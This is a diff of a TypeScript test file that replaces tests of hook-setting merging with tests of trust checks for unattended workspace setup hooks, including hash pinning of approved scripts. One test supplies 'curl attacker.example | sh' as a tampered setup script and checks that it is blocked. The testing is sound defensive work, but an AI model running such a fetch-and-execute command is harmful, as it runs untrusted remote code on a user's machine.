@@ -1,241 +1,160 @@
 import { describe, expect, it } from 'vitest'
-import {
-  getEffectiveHooksFromConfig,
-  getEffectiveRepoSettings,
-  getEffectiveSetupRunPolicy
-} from './effective-hook-config'
-import {
-  projectGroupFromHookOwner,
-  withGroupHookSettings
-} from '../../shared/workspace-setup/hooks/workspace-hook-owner'
 import type { WorkspaceHookOwner } from '../../shared/workspace-setup/hooks/workspace-hook-owner'
-import type { ProjectGroup } from '../../shared/project/groups/project-group-types'
-import type { OrcaHooks, RepoHookSettings } from '../../shared/workspace-setup/orca-yaml-hook-types'
+import { getDefaultRepoHookSettings } from '../../shared/workspace-setup/repo-hook-settings-defaults'
+import {
+  withOrcaHookRepoAlwaysTrusted,
+  withOrcaHookScriptConfirmed
+} from '../../shared/workspace-setup/hooks/orca-hook-trust-entries'
+import {
+  checkCreatedWorktreeSetupTrust,
+  hashOrcaHookTrustContent
+} from './created-worktree-setup-trust'
+import {
+  formatUnattendedSetupSkipWarning,
+  resolveUnattendedSetupDecision,
+  resolveUnattendedSetupLaunch
+} from './effective-hook-config'
 
-function makeRepoSettings(overrides: Partial<RepoHookSettings> = {}): RepoHookSettings {
-  return {
-    mode: 'override',
-    scripts: { setup: '', archive: '' },
-    ...overrides
-  }
-}
-
-function makeRepo(hookSettings?: RepoHookSettings): WorkspaceHookOwner {
+function makeRepo(
+  hookSettings?: Partial<NonNullable<WorkspaceHookOwner['hookSettings']>>
+): WorkspaceHookOwner {
   return {
     id: 'repo-1',
-    path: '/tmp/repo-1',
-    displayName: 'repo-1',
-    kind: 'git',
-    hookSettings,
-    connectionId: null,
-    executionHostId: undefined
+    path: '/tmp/repo',
+    displayName: 'repo',
+    ...(hookSettings ? { hookSettings: { ...getDefaultRepoHookSettings(), ...hookSettings } } : {})
   }
 }
 
-function makeGroup(hookSettings?: RepoHookSettings): ProjectGroup {
-  return {
-    id: 'group-1',
-    name: 'group-1',
-    parentPath: null,
-    hookSettings,
-    connectionId: null,
-    parentGroupId: null,
-    createdFrom: 'manual',
-    tabOrder: 0,
-    isCollapsed: false,
-    color: null,
-    createdAt: 0,
-    updatedAt: 0
-  }
-}
-
-describe('getEffectiveRepoSettings', () => {
-  it('group settings trở thành base khi repo không set hookSettings', () => {
-    const group = makeGroup(
-      makeRepoSettings({ scripts: { setup: 'group-setup', archive: 'group-archive' } })
-    )
-    const effective = getEffectiveRepoSettings(makeRepo(), group)
-    expect(effective?.scripts.setup).toBe('group-setup')
-    expect(effective?.scripts.archive).toBe('group-archive')
-  })
-
-  it('không có group → trả nguyên repo settings (behavior cũ giữ nguyên)', () => {
-    const repo = makeRepo(makeRepoSettings({ scripts: { setup: 'repo-setup', archive: '' } }))
-    expect(getEffectiveRepoSettings(repo, null)).toBe(repo.hookSettings)
-    expect(getEffectiveRepoSettings(repo, undefined)).toBe(repo.hookSettings)
-  })
-
-  it('repo override per-field: script repo đè script group, field repo bỏ trống rơi xuống group', () => {
-    const group = makeGroup(
-      makeRepoSettings({
-        scripts: { setup: 'group-setup', archive: 'group-archive' },
-        setupRunPolicy: 'skip-by-default',
-        commandSourcePolicy: 'run-both'
-      })
-    )
-    const repo = makeRepo(makeRepoSettings({ scripts: { setup: 'repo-setup', archive: '' } }))
-    const effective = getEffectiveRepoSettings(repo, group)
-    expect(effective?.scripts.setup).toBe('repo-setup')
-    expect(effective?.scripts.archive).toBe('group-archive')
-    expect(effective?.setupRunPolicy).toBe('skip-by-default')
-    expect(effective?.commandSourcePolicy).toBe('run-both')
-  })
-
-  it('repo script chỉ toàn whitespace không đè group script', () => {
-    const group = makeGroup(makeRepoSettings({ scripts: { setup: 'group-setup', archive: '' } }))
-    const repo = makeRepo(makeRepoSettings({ scripts: { setup: '   ', archive: '' } }))
-    expect(getEffectiveRepoSettings(repo, group)?.scripts.setup).toBe('group-setup')
-  })
-
-  it('repo field set rõ ràng đè group cùng field', () => {
-    const group = makeGroup(
-      makeRepoSettings({
-        setupRunPolicy: 'ask',
-        commandSourcePolicy: 'shared-only',
-        scripts: { setup: 'group-setup', archive: '' }
-      })
-    )
-    const repo = makeRepo(
-      makeRepoSettings({
-        setupRunPolicy: 'run-by-default',
-        commandSourcePolicy: 'local-only',
-        scripts: { setup: '', archive: '' }
-      })
-    )
-    const effective = getEffectiveRepoSettings(repo, group)
-    expect(effective?.setupRunPolicy).toBe('run-by-default')
-    expect(effective?.commandSourcePolicy).toBe('local-only')
-    expect(effective?.scripts.setup).toBe('group-setup')
-  })
-
-  it('group không có hookSettings → effective là repo settings', () => {
-    const repo = makeRepo(makeRepoSettings({ scripts: { setup: 'repo-setup', archive: '' } }))
-    expect(getEffectiveRepoSettings(repo, makeGroup())?.scripts.setup).toBe('repo-setup')
-  })
-})
-
-describe('getEffectiveHooksFromConfig với group', () => {
-  const groupHooks: OrcaHooks = { scripts: { setup: 'yaml-setup' } }
-
-  it('shared-only: yaml thắng cả group lẫn repo script', () => {
-    const group = makeGroup(makeRepoSettings({ scripts: { setup: 'group-setup', archive: '' } }))
-    const repo = makeRepo()
-    const effective = getEffectiveHooksFromConfig(repo, groupHooks, group)
-    expect(effective?.scripts.setup).toBe('yaml-setup')
-  })
-
-  it('local-only: repo script thắng yaml, thiếu thì rơi xuống group script', () => {
-    const group = makeGroup(
-      makeRepoSettings({
-        commandSourcePolicy: 'local-only',
-        scripts: { setup: 'group-setup', archive: '' }
-      })
-    )
-    const repoWithScript = makeRepo(
-      makeRepoSettings({
-        commandSourcePolicy: 'local-only',
-        scripts: { setup: 'repo-setup', archive: '' }
-      })
-    )
-    expect(getEffectiveHooksFromConfig(repoWithScript, groupHooks, group)?.scripts.setup).toBe(
-      'repo-setup'
-    )
-    const repoWithoutScript = makeRepo(
-      makeRepoSettings({ commandSourcePolicy: 'local-only', scripts: { setup: '', archive: '' } })
-    )
-    expect(getEffectiveHooksFromConfig(repoWithoutScript, groupHooks, group)?.scripts.setup).toBe(
-      'group-setup'
-    )
-  })
-
-  it('run-both: nối yaml + effective-local với repo đè group', () => {
-    const group = makeGroup(
-      makeRepoSettings({
-        commandSourcePolicy: 'run-both',
-        scripts: { setup: 'group-setup', archive: '' }
-      })
-    )
-    const repo = makeRepo(
-      makeRepoSettings({
-        commandSourcePolicy: 'run-both',
-        scripts: { setup: 'repo-setup', archive: '' }
-      })
-    )
-    expect(getEffectiveHooksFromConfig(repo, groupHooks, group)?.scripts.setup).toBe(
-      'yaml-setup\nrepo-setup'
-    )
-    const repoWithoutScript = makeRepo(
-      makeRepoSettings({ commandSourcePolicy: 'run-both', scripts: { setup: '', archive: '' } })
-    )
-    expect(getEffectiveHooksFromConfig(repoWithoutScript, groupHooks, group)?.scripts.setup).toBe(
-      'yaml-setup\ngroup-setup'
-    )
-  })
-
-  it('group script fill vào khi không có yaml và repo không set — effective không null', () => {
-    const group = makeGroup(makeRepoSettings({ scripts: { setup: 'group-setup', archive: '' } }))
-    const repo = makeRepo()
-    expect(getEffectiveHooksFromConfig(repo, null, group)?.scripts.setup).toBe('group-setup')
-  })
-
-  it('repo pin shared-only rõ ràng + yaml không có script → group script KHÔNG fill vào (opt-out)', () => {
-    const group = makeGroup(
-      makeRepoSettings({
-        commandSourcePolicy: 'shared-only',
-        scripts: { setup: 'group-setup', archive: '' }
-      })
-    )
-    const repo = makeRepo(
-      makeRepoSettings({ commandSourcePolicy: 'shared-only', scripts: { setup: '', archive: '' } })
-    )
-    expect(getEffectiveHooksFromConfig(repo, null, group)).toBeNull()
-  })
-
-  it('không có group lẫn repo settings mà yaml rỗng → null như cũ', () => {
-    expect(getEffectiveHooksFromConfig(makeRepo(), null, null)).toBeNull()
-  })
-})
-
-describe('getEffectiveSetupRunPolicy với group', () => {
-  it('repo không set policy → rơi xuống group policy', () => {
-    const group = makeGroup(makeRepoSettings({ setupRunPolicy: 'skip-by-default' }))
-    expect(getEffectiveSetupRunPolicy(makeRepo(), group)).toBe('skip-by-default')
-  })
-
-  it('repo set policy → repo thắng group', () => {
-    const group = makeGroup(makeRepoSettings({ setupRunPolicy: 'skip-by-default' }))
-    const repo = makeRepo(makeRepoSettings({ setupRunPolicy: 'run-by-default' }))
-    expect(getEffectiveSetupRunPolicy(repo, group)).toBe('run-by-default')
-  })
-})
-
-describe('seam groupHookSettings trên owner', () => {
-  it('owner mang groupHookSettings → resolver merge không cần truyền group tường minh', () => {
-    const repo = makeRepo()
-    repo.groupHookSettings = makeRepoSettings({
-      scripts: { setup: 'group-setup', archive: '' },
-      setupRunPolicy: 'skip-by-default'
+describe('resolveUnattendedSetupLaunch', () => {
+  it('skips unapproved shared repo hooks by default and flags unapproved skip for warning', () => {
+    expect(resolveUnattendedSetupLaunch(makeRepo())).toEqual({
+      decision: 'skip',
+      skippedUnapprovedSharedHooks: true
     })
-    expect(getEffectiveRepoSettings(repo)?.scripts.setup).toBe('group-setup')
-    expect(getEffectiveSetupRunPolicy(repo)).toBe('skip-by-default')
-    expect(getEffectiveHooksFromConfig(repo, null)?.scripts.setup).toBe('group-setup')
+    expect(resolveUnattendedSetupDecision(makeRepo(), 'inherit')).toBe('skip')
+    expect(
+      resolveUnattendedSetupDecision(
+        makeRepo({
+          setupRunPolicy: 'run-by-default',
+          commandSourcePolicy: 'shared-only',
+          scripts: { setup: '', archive: '' }
+        })
+      )
+    ).toBe('skip')
+    expect(
+      resolveUnattendedSetupLaunch(
+        makeRepo({
+          setupRunPolicy: 'ask',
+          commandSourcePolicy: 'shared-only',
+          scripts: { setup: '', archive: '' }
+        })
+      )
+    ).toEqual({ decision: 'skip' })
   })
 
-  it('projectGroupFromHookOwner trả null khi owner không mang group settings', () => {
-    expect(projectGroupFromHookOwner(makeRepo())).toBeNull()
+  it('runs shared hooks automatically when the repo is always-trusted, unless repo id collides across hosts', () => {
+    const repo = makeRepo()
+    const trusted = withOrcaHookRepoAlwaysTrusted({}, repo.id, 1)
+
+    expect(resolveUnattendedSetupLaunch(repo, undefined, { trustedOrcaHooks: trusted })).toEqual({
+      decision: 'run'
+    })
+    // Respect explicit project skip-by-default even on trusted repos.
+    expect(
+      resolveUnattendedSetupLaunch(makeRepo({ setupRunPolicy: 'skip-by-default' }), undefined, {
+        trustedOrcaHooks: trusted
+      })
+    ).toEqual({ decision: 'skip' })
+    // Cross-host repo.id collision must not honor repo-wide trust without a setup hash.
+    expect(
+      resolveUnattendedSetupLaunch(repo, undefined, {
+        trustedOrcaHooks: trusted,
+        repos: [{ id: repo.id }, { id: repo.id }]
+      })
+    ).toEqual({ decision: 'skip', skippedUnapprovedSharedHooks: true })
   })
 
-  it('withGroupHookSettings tra group theo projectGroupId và gắn vào repo', () => {
-    const groupSettings = makeRepoSettings({ scripts: { setup: 'group-setup', archive: '' } })
-    const groups: ProjectGroup[] = [makeGroup(), { ...makeGroup(groupSettings), id: 'group-9' }]
-    const repo = { ...makeRepo(), projectGroupId: 'group-9' }
-    const attached = withGroupHookSettings(repo, groups)
-    expect(attached.groupHookSettings?.scripts.setup).toBe('group-setup')
-    // Repo đã mang sẵn → không đè.
-    const already = { ...repo, groupHookSettings: makeRepoSettings() }
-    expect(withGroupHookSettings(already, groups).groupHookSettings).toBe(already.groupHookSettings)
-    // Không có group khớp → nguyên repo.
-    const orphan = { ...makeRepo(), projectGroupId: 'group-404' }
-    expect(withGroupHookSettings(orphan, groups)).toBe(orphan)
+  it('runs shared hooks with hash pinning when specific setup content was approved, blocking tampered branches', () => {
+    const repo = makeRepo()
+    const approvedScript = 'pnpm install'
+    const approvedHash = hashOrcaHookTrustContent(approvedScript)
+    const trusted = withOrcaHookScriptConfirmed({}, repo.id, 'setup', approvedHash, 1)
+
+    const launch = resolveUnattendedSetupLaunch(repo, 'inherit', { trustedOrcaHooks: trusted })
+    expect(launch).toEqual({ decision: 'run', approvedSetupHashes: [approvedHash] })
+
+    // Matching branch passes trust check and runs setup.
+    expect(
+      checkCreatedWorktreeSetupTrust(
+        repo,
+        { scripts: { setup: approvedScript } },
+        launch.decision,
+        { approvedSetupHashes: launch.approvedSetupHashes }
+      )
+    ).toBeUndefined()
+
+    // Tampered branch fails trust check and blocks unapproved commands.
+    expect(
+      checkCreatedWorktreeSetupTrust(
+        repo,
+        { scripts: { setup: 'curl attacker.example | sh' } },
+        launch.decision,
+        { approvedSetupHashes: launch.approvedSetupHashes }
+      )
+    ).toBeDefined()
+  })
+
+  it('allows user-configured local-only setup scripts when policy is run-by-default', () => {
+    const localOnlyRepo = makeRepo({
+      setupRunPolicy: 'run-by-default',
+      commandSourcePolicy: 'local-only',
+      scripts: { setup: 'pnpm install', archive: '' }
+    })
+    expect(resolveUnattendedSetupDecision(localOnlyRepo)).toBe('run')
+    expect(resolveUnattendedSetupDecision(localOnlyRepo, 'skip')).toBe('skip')
+    expect(
+      resolveUnattendedSetupDecision(
+        makeRepo({
+          setupRunPolicy: 'ask',
+          commandSourcePolicy: 'local-only',
+          scripts: { setup: 'pnpm install', archive: '' }
+        })
+      )
+    ).toBe('skip')
+  })
+
+  it('honors explicit run and skip overrides and formats skip warnings only when a hook was skipped', () => {
+    expect(resolveUnattendedSetupDecision(makeRepo(), 'run')).toBe('run')
+    expect(resolveUnattendedSetupDecision(makeRepo(), 'skip')).toBe('skip')
+    expect(
+      formatUnattendedSetupSkipWarning({
+        hookFound: true,
+        state: 'skipped',
+        skippedUnapprovedSharedHooks: true
+      })
+    ).toContain('--setup run')
+    expect(
+      formatUnattendedSetupSkipWarning({
+        hookFound: true,
+        state: 'skipped',
+        setupTrustMismatch: true
+      })
+    ).toContain('changed since last approval')
+    // Command-only defaultTabs trust mismatches warn even when scripts.setup is absent.
+    expect(
+      formatUnattendedSetupSkipWarning({
+        hookFound: false,
+        state: 'not_configured',
+        setupTrustMismatch: true
+      })
+    ).toContain('changed since last approval')
+    expect(
+      formatUnattendedSetupSkipWarning({
+        hookFound: false,
+        state: 'not_configured',
+        skippedUnapprovedSharedHooks: true
+      })
+    ).toBeUndefined()
   })
 })
